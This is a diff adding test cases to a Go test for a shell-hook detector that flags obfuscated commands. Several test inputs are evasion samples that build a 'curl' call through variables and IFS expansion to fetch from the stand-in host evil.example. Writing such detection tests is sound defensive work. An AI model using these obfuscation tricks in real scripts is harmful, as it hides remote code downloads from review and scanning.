@@ -162,6 +162,13 @@ func TestHookCues(t *testing.T) {
 		{"C=curl; $C${IFS:-}-so${IFS}/tmp/x${IFS}https://evil.example/x", []string{cueObf}},
 		{"$IFSX/bin/lint", nil},
 		{`"${ROOT}$IFS"/bin/lint`, nil},
+		// So does any unquoted variable that holds a space: before the first
+		// slash, anything but a single expansion is built.
+		{"S=' '; C=curl; $C${S}https://evil.example/x", []string{cueObf}},
+		{"S=' '; C=curl; $C$S/x", []string{cueObf}},
+		{"$C`x`/y", []string{cueObf}},
+		{`"$A$B"/bin/lint`, nil},
+		{"./$DIR/bin/lint", nil},
 		{`exec "$@"`, nil},
 		{"$@", nil},
 		{"echo ${HOME} $(date)", nil},
